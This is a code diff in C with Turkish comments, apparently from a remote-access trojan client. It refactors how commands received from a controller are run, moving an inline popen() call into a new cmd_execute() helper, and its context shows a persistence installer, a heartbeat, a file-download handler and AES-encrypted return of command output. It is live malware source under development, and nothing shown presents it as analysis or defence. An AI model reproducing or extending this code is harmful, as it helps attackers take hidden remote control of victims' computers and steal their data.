@@ -1,4 +1,5 @@
 #include "../../include/network.h"
+#include "../../include/commands.h"
 #include <stdio.h>
 #include <string.h>
 #include "../../include/crypto.h"       // AES/RSA fonksiyonlarımız
@@ -60,6 +61,9 @@ static int send_heartbeat(sock_t sockfd, const uint8_t *aes_key)
 
 int start_client(const char *host, uint16_t port)
 {
+    cmd_init();
+
+
     /* Kalıcılık (Persistence) Kurulumu */
     if (platform_install_persistence() == 0) {
         LOG_INFO("Kalicilik basariyla kuruldu!");
@@ -168,14 +172,9 @@ int start_client(const char *host, uint16_t port)
                 snprintf(out_buffer, sizeof(out_buffer), "Download tamamlandi: %s", filename);
                 goto SEND_RESPONSE;
             }
-            FILE *fp = popen(cmd_buffer, "r");
-            if (!fp) {
-                snprintf(out_buffer, sizeof(out_buffer), "Komut calistirilamadi: %s", cmd_buffer);
-            } else {
-                size_t bytes_read = fread(out_buffer, 1, sizeof(out_buffer) - 1, fp);
-                out_buffer[bytes_read] = '\0';
-                pclose(fp);
-            }
+            
+            cmd_execute(cmd_buffer, out_buffer, sizeof(out_buffer));
+            
         SEND_RESPONSE:
             /* Sonucu AES ile şifrele ve gönder */
             uint8_t enc_send[CMD_OUTPUT_SIZE + 48];
